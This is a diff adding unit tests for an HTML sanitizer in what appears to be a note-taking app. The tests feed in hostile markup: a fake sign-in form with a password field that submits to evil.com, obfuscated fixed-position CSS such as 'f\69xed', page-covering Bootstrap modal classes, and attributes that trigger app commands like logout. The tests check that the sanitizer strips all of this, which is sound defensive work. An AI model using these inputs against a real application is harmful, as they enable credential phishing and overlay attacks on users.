@@ -23,6 +23,11 @@ describe("sanitizeNoteContentHtml", () => {
         expect(sanitizeNoteContentHtml(html)).toBe(html);
     });
 
+    it("preserves the target of a link set to open in a new tab", () => {
+        const html = '<a href="https://example.com" target="_blank" rel="noopener noreferrer">Link</a>';
+        expect(sanitizeNoteContentHtml(html)).toBe(html);
+    });
+
     it("preserves internal note links with data attributes", () => {
         const html = '<a class="reference-link" href="#root/abc123" data-note-path="root/abc123">My Note</a>';
         const result = sanitizeNoteContentHtml(html);
@@ -188,6 +193,54 @@ describe("sanitizeNoteContentHtml", () => {
         const html = '<link rel="stylesheet" href="evil.css"><p>Text</p>';
         const result = sanitizeNoteContentHtml(html);
         expect(result).not.toContain("<link");
+    });
+
+    // --- Blocks what covers the app or acts on it ---
+
+    it("keeps what a form holds, but nothing that submits it", () => {
+        const html = '<form action="https://evil.com"><p>Sign in</p><input type="password">'
+            + '<button form="login" formaction="https://evil.com">Go</button></form>'
+            + "<dialog open>Text</dialog>";
+        expect(sanitizeNoteContentHtml(html))
+            .toBe('<p>Sign in</p><input type="password"><button>Go</button>Text');
+
+        const list = '<ul class="todo-list"><li><label><input type="checkbox" disabled="disabled">'
+            + "Task</label></li></ul>";
+        expect(sanitizeNoteContentHtml(list)).toContain('<input type="checkbox"');
+    });
+
+    it("removes only the position that takes an element out of the note", () => {
+        const styles = (style: string) => {
+            const div = document.createElement("div");
+            div.innerHTML = sanitizeNoteContentHtml(`<p style="${style}">x</p>`);
+            return div.querySelector("p")?.getAttribute("style");
+        };
+        for (const position of [ "fixed", "FIXED !important", "f\\69xed", "var(--p)" ]) {
+            const style = styles(`position: ${position}; color: red; --p: fixed`);
+            expect(style, position).toMatch(/color:\s*red/);
+            expect(style, position).not.toMatch(/position/i);
+        }
+        // Any other style is kept exactly as the note stores it.
+        for (const style of [
+            "color:hsl(0,75%,60%);--tn-text-color:hsl(0,75%,60%);", "width:50%;position:relative",
+            "position:absolute;left:1px", "background-position:center"
+        ]) {
+            expect(styles(style)).toBe(style);
+        }
+    });
+
+    it("strips the classes with which Bootstrap covers the page, and no other", () => {
+        expect(sanitizeNoteContentHtml('<div class="modal show a"><p class="fixed-top">x</p></div>'))
+            .toBe('<div class="show a"><p>x</p></div>');
+        const kept = '<p class="modal-body  todo-list__label">x</p>';
+        expect(sanitizeNoteContentHtml(kept)).toBe(kept);
+    });
+
+    it("strips the attributes that the app, Bootstrap and Reveal.js act on", () => {
+        const result = sanitizeNoteContentHtml('<p data-trigger-command="logout" data-note-id="a"'
+            + ' data-bs-toggle="modal" data-bs-target="#x" data-preview-link="/share/a"'
+            + ' data-background-iframe="/share/a" popover="auto" popovertarget="b">x</p>');
+        expect(result).toBe('<p data-note-id="a">x</p>');
     });
 
     // --- Edge cases ---
